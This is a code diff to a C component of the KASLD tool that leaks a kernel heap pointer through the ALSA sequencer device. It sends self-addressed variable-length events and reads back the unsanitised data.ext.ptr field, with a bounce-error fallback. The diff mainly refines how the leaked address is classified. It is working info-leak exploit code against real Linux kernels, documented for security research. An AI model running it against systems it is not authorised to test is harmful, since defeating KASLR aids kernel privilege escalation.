@@ -1,6 +1,6 @@
 // This file is part of KASLD - https://github.com/bcoles/kasld
 //
-// Leak a kernel direct-map address from the ALSA sequencer variable-length
+// Leak a kernel heap address from the ALSA sequencer variable-length
 // event header (unsanitised `data.ext.ptr` returned by snd_seq_read()).
 //
 // When a variable-length (SNDRV_SEQ_EVENT_LENGTH_VARIABLE) sequencer event is
@@ -11,8 +11,20 @@
 // userspace; before the fix it stripped only the length flags and left
 // `data.ext.ptr` set, so an unprivileged /dev/snd/seq client that writes a
 // variable event to itself and reads it back recovers the raw pool-cell
-// address. The default event pools are small (200/500 cells, ~13-32 KiB), so
-// the pointer is kmalloc'd into the linear map — a direct-map VA.
+// address.
+//
+// Which region holds that cell is not established, and no local test settles
+// it. snd_seq_pool_init() (sound/core/seq/seq_memory.c) allocates the pool with
+// kvmalloc — a kmalloc that falls back to vmalloc, as it does on arm32 — and
+// before fd7ae83de11a ("ALSA: seq: Use kvmalloc() for cell pools") it called
+// vmalloc outright, where every cell is a vmalloc address. On x86_64 both
+// regions lie inside the window
+// kasld_addr_is_directmap() draws, so the address cannot be attributed by
+// range: a vmalloc cell taken for a linear-map one places the direct-map base
+// above the truth and, against the max_pfn span, pins it there. The value is
+// emitted as REGION_DIRECTMAP_BAND — an exact address whose region rests on a
+// window test — which bounds the linear-map base below the sound floor and so
+// shapes the likely window alone.
 //
 // The leak was found and fixed by Kyle Zeng <kylebot@openai.com>:
 //   705dd6dcbc0e ("ALSA: seq: Clear variable event pointer on read").
@@ -25,13 +37,13 @@
 // live: pre-fix, a failed delivery bounced a fixed-length KERNEL_ERROR event
 // back to the sender carrying data.quote.event — a pool-cell pointer at the
 // same offset (20) as data.ext.ptr. It is triggered by enabling
-// SNDRV_SEQ_FILTER_ BOUNCE and queueing an event to a nonexistent destination,
-// and yields the same direct-map / page_offset quantity.
+// SNDRV_SEQ_FILTER_BOUNCE and queueing an event to a nonexistent destination,
+// and yields the same page_offset quantity.
 //
-//   Data leaked:      a struct snd_seq_event_cell * (kvmalloc pool cell,
-//                     direct-map VA)
+//   Data leaked:      a struct snd_seq_event_cell * (event pool cell; a kernel
+//                     heap VA, in the linear map or in vmalloc)
 //   Kernel subsystem: sound/core/seq — snd_seq_read() variable-event header
-//   Address type:     virtual (direct map / linear region)
+//   Address type:     virtual (direct-map band)
 //   Method:           parsed (data.ext.ptr field of the read-back event)
 //   Privilege:        unprivileged — /dev/snd/seq, reachable via the
 //                     systemd-logind `uaccess` ACL granted to a logged-in
@@ -45,19 +57,20 @@
 //
 // This is a live host probe: it drives the running kernel's sequencer and the
 // leaked address is this machine's, not reproducible from a captured tree. It
-// emits ONLY when the read-back pointer lands in this arch's direct-map window
-// (kasld_addr_is_directmap): on a patched kernel (data.ext.ptr == NULL), a
-// coupled arch whose direct-map window is empty, or a small-lowmem/fragmented
-// arch where kvmalloc falls back to vmalloc (the leaked cell is then a vmalloc
-// address, not direct-map — observed on arm32), it is a silent no-op rather
-// than mislabelling a non-direct-map pointer — sound by construction.
+// emits ONLY where kasld_addr_classify() answers with the direct-map band: on a
+// patched kernel (data.ext.ptr == NULL), on a coupled arch whose direct-map
+// window is empty, and wherever the text or module band admits the address too,
+// nothing is emitted. On arm64 that last case follows the paging mode: a
+// 48-bit VA kernel's linear map starts at 0xffff000000000000, above
+// MODULES_START, so the module band admits every cell and nothing is emitted;
+// a 52-bit VA kernel's starts at 0xfff0000000000000, below it, and the cell is
+// attributed.
 //
-// Engine fit: emitted as a VIRT REGION_DIRECTMAP interior sample. Every
-// kvmalloc/kmalloc object lives in the linear map, so the address bounds
-// Q_PAGE_OFFSET from above (directmap_page_offset_bounds). Useful on x86_64
-// where the direct map is randomized (CONFIG_RANDOMIZE_MEMORY); a no-op where
-// PAGE_OFFSET is fixed. Arch-independent (the value is a kernel heap VA on any
-// architecture).
+// Engine fit: a VIRT REGION_DIRECTMAP_BAND interior sample, which
+// directmap_page_offset_bounds reads as its own provenance class. Useful on
+// x86_64 where the direct map is randomized (CONFIG_RANDOMIZE_MEMORY); a no-op
+// where PAGE_OFFSET is fixed. The leak itself fires on any architecture; what
+// varies is whether the address can be attributed.
 //
 // Mitigations:
 //   Patched by clearing data.ext.ptr on read (v7.2). Otherwise the only gate is
@@ -196,14 +209,13 @@ KASLD_EXPLAIN(
     "Opens /dev/snd/seq, creates a port, and sends a variable-length (SysEx) "
     "sequencer event addressed to itself via direct dispatch, then reads it "
     "back. Before commit 705dd6dcbc0e, snd_seq_read() returned the event "
-    "header with data.ext.ptr still pointing at the kvmalloc'd pool cell that "
-    "holds the chained payload - a kernel direct-map address that bounds "
-    "the direct-map base. Holds many clients open at once so their pools land "
-    "at "
-    "different direct-map addresses, and emits the lowest (tightest "
-    "page_offset ceiling) and highest (interior floor witness). Unprivileged "
-    "via"
-    "the /dev/snd/seq device ACL and independent of kptr_restrict (raw "
+    "header with data.ext.ptr still pointing at the pool cell that holds the "
+    "chained payload - a kernel heap address, in the linear map or in vmalloc, "
+    "which bounds the direct-map base in the likely window. Holds many clients "
+    "open at once so their pools land at different addresses, and emits the "
+    "lowest (tightest page_offset ceiling) and highest (interior floor "
+    "witness). Unprivileged via the /dev/snd/seq device ACL and independent "
+    "of kptr_restrict (raw "
     "copy_to_user, not %pK). If that path is patched, falls back to the "
     "bounce_error_event leak (commit efc86691e4d8): a delivery error bounces a "
     "KERNEL_ERROR event back carrying the same kind of pool-cell pointer. "
@@ -215,6 +227,25 @@ KASLD_META("method:parsed\n"
            "discloses:virtual\n"
            "source:live\n"
            "patch:v7.2\n");
+
+/* The region a published cell carries, named once so the gate below and every
+ * emitter agree: an exact address whose region rests on a window test. The
+ * non-band REGION_DIRECTMAP would assert membership the source does not
+ * establish, and kasld_addr_classify() never answers with it, so naming it here
+ * admits nothing and the gate's own test fails. */
+#define SEQ_REGION REGION_DIRECTMAP_BAND
+
+/* Whether a read-back pointer can be published. The cell's region is not
+ * established (see the header), so the classifier's band answer is what admits
+ * it: a value outside the kernel address space, or one the text or module band
+ * admits as readily, carries no attribution and is dropped. */
+static int seq_addr_usable(unsigned long a) {
+  return a != 0 && kasld_addr_classify(a) == SEQ_REGION;
+}
+
+/* The disposition a dropped pointer carries: a pointer came back, so the leak
+ * is open and only its region is undecided (see kasld_disp_inconclusive). */
+#define SEQ_UNATTRIBUTED "a pool-cell pointer returned but no region admits it"
 
 /* Perform one self-addressed variable-event round trip on an already-open
  * sequencer client `fd`. On success stores the read-back data.ext.ptr in *out
@@ -283,7 +314,7 @@ static int seq_leak_on_fd(int fd, unsigned long *out) {
  * then queue an event (non-direct, so it is eligible to bounce) to a
  * nonexistent destination client; delivery fails and the bounce lands in this
  * client's own input FIFO. Stores the pointer in *out (0 if none). Yields the
- * same direct-map / page_offset quantity as the primary path. */
+ * same page_offset quantity as the primary path. */
 static int seq_leak_bounce(int fd, unsigned long *out) {
   *out = 0;
 
@@ -417,38 +448,43 @@ int main(int argc, char **argv) {
      * sibling that can still be live — before concluding patched. */
     unsigned long baddr = 0;
     seq_leak_bounce(fd0, &baddr);
-    if (baddr && kasld_addr_is_directmap(baddr)) {
-      kasld_found("leaked direct-map pointer via seq bounce_error_event: 0x%lx",
+    if (seq_addr_usable(baddr)) {
+      kasld_found("leaked pool-cell pointer via seq bounce_error_event: 0x%lx",
                   baddr);
-      kasld_result_sample(KASLD_TYPE_VIRT, REGION_DIRECTMAP, baddr, NULL,
+      kasld_result_sample(KASLD_TYPE_VIRT, SEQ_REGION, baddr, NULL,
                           CONF_PARSED);
       close(fd0);
       return 0;
     }
-    kasld_err("data.ext.ptr NULL and no bounce leak (patched: 705dd6dcbc0e"
-              " + efc86691e4d8)");
+    if (baddr != 0) {
+      kasld_err("bounce leak 0x%lx carries no direct-map attribution "
+                "(coupled arch, or another region admits it) - nothing to emit",
+                baddr);
+      close(fd0);
+      return kasld_disp_inconclusive(SEQ_UNATTRIBUTED);
+    }
+    /* The primary fix is confirmed: data.ext.ptr read back NULL, and that is
+     * the commit this component is tagged with. Whether the sibling is patched
+     * is a separate question the fallback does not settle — no pointer can
+     * mean a fixed bounce or a bounce that never arrived. */
+    kasld_err("data.ext.ptr NULL (patched: 705dd6dcbc0e); the bounce fallback"
+              " (efc86691e4d8) returned no pointer");
     close(fd0);
     return 0;
   }
-  if (!kasld_addr_is_directmap(addr)) {
-    /* The pool is kvmalloc'd: on a 64-bit host the ~KiB allocation lands in the
-     * direct map, but on a small-lowmem / fragmented arch (e.g. arm32) kvmalloc
-     * can fall back to vmalloc, and on coupled arches the direct-map window is
-     * empty. Such an address is a real leak but not a page_offset witness, so
-     * emit nothing rather than mislabel a vmalloc pointer as direct-map. */
-    kasld_err("leaked pointer 0x%lx is outside the direct-map window "
-              "(kvmalloc in vmalloc, or coupled arch) - nothing to emit",
+  if (!seq_addr_usable(addr)) {
+    kasld_err("leaked pointer 0x%lx carries no direct-map attribution "
+              "(coupled arch, or another region admits it) - nothing to emit",
               addr);
     close(fd0);
-    return 0;
+    return kasld_disp_inconclusive(SEQ_UNATTRIBUTED);
   }
 
   /* Vulnerable. Keep the first client open and open as many more concurrently
    * as the kernel allows (bounded by SNDRV_SEQ_MAX_CLIENTS and RLIMIT_NOFILE);
-   * each yields a pointer into its own pool. The leaked pointer is an interior
-   * direct-map address, so it bounds page_offset from above: the LOWEST across
-   * the batch is the tightest ceiling and the HIGHEST is the best interior
-   * floor witness. Both are always sound (page_offset <= any sample). */
+   * each yields a pointer into its own pool. The LOWEST across the batch gives
+   * the tightest page_offset ceiling and the HIGHEST the best interior floor
+   * witness. */
   fds[nfd++] = fd0;
   unsigned long lo = addr, hi = addr;
   int hits = 1;
@@ -458,7 +494,7 @@ int main(int argc, char **argv) {
       break; /* client/fd limit reached — enough samples held */
     fds[nfd++] = fd;
     unsigned long a = 0;
-    if (seq_leak_on_fd(fd, &a) < 0 || a == 0 || !kasld_addr_is_directmap(a))
+    if (seq_leak_on_fd(fd, &a) < 0 || !seq_addr_usable(a))
       continue;
     hits++;
     if (a < lo)
@@ -470,14 +506,13 @@ int main(int argc, char **argv) {
   for (int i = 0; i < nfd; i++)
     close(fds[i]);
 
-  kasld_found("leaked %d direct-map pool-cell pointer(s) from %d concurrent "
+  kasld_found("leaked %d pool-cell pointer(s) from %d concurrent "
               "clients; lowest 0x%lx highest 0x%lx",
               hits, nfd, lo, hi);
 
   /* Lowest = tightest page_offset ceiling; highest = interior floor witness. */
-  kasld_result_sample(KASLD_TYPE_VIRT, REGION_DIRECTMAP, lo, NULL, CONF_PARSED);
+  kasld_result_sample(KASLD_TYPE_VIRT, SEQ_REGION, lo, NULL, CONF_PARSED);
   if (hi != lo)
-    kasld_result_sample(KASLD_TYPE_VIRT, REGION_DIRECTMAP, hi, NULL,
-                        CONF_PARSED);
+    kasld_result_sample(KASLD_TYPE_VIRT, SEQ_REGION, hi, NULL, CONF_PARSED);
   return 0;
 }
